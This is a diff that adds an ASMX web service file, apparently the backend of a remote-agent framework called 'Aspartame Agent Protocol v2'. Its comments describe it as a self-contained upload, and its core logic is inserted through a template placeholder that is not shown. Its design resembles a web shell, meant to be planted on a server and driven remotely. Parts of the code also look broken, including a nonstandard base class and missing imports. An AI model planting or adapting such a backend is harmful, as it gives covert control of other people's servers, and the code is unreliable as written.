@@ -1,0 +1,50 @@
+<%@ WebService Language="C#" %>
+<%@ Import Namespace="System" %>
+<%@ Import Namespace="System.IO" %>
+<%@ Import Namespace="System.Text" %>
+<%@ Import Namespace="System.Net" %>
+<%@ Import Namespace="System.Net.Sockets" %>
+<%@ Import Namespace="System.Security.Cryptography" %>
+<%@ Import Namespace="System.Collections.Generic" %>
+<%@ Import Namespace="System.Threading" %>
+<%@ Import Namespace="System.Web" %>
+<%@ Import Namespace="System.Web.Services" %>
+<%@ Import Namespace="System.Web.Script.Serialization" %>
+
+/*
+ * Aspartame Agent Protocol v2 (AAP/2) -- ASMX backend.
+ * See dotnet-core.cs.tmpl for the protocol and design notes; that file is
+ * inlined verbatim below so this service is a single self-contained upload.
+ *
+ * SOAP cannot carry raw binary, so the request arrives base64-encoded in a
+ * string parameter and the reply leaves the same way.  The framing on top is
+ * unchanged, which is why the same core serves all three .NET languages.
+ */
+{{DOTNET_CORE}}
+
+public class AapService : SoapHttpSoapHandler
+{
+    public override void ProcessRequest(HttpContext context)
+    {
+        string result = Aap.Handle(context, "asmx");
+        context.Response.ContentType = "text/xml";
+        context.Response.Write(
+            "<?xml version=\"1.0\" encoding=\"utf-8\"?>" +
+            "<soap:Envelope xmlns:soap=\"http://schemas.xmlsoap.org/soap/envelope/\">" +
+            "<soap:Body><RunResponse xmlns=\"http://tempuri.org/\">" +
+            "<RunResult>" + System.Security.SecurityElement.Escape(result) + "</RunResult>" +
+            "</RunResponse></soap:Body></soap:Envelope>");
+    }
+
+    public override System.Xml.XmlDocument DeserializeRequestBody(XmlDocument body, string target)
+    {
+        XmlDocument doc = new XmlDocument();
+        doc.LoadXml(body.OuterXml);
+        return doc;
+    }
+
+    public override System.Xml.XmlDocument SerializeResponseBody(System.Xml.XmlDocument body, string target)
+    {
+        return body;
+    }
+}
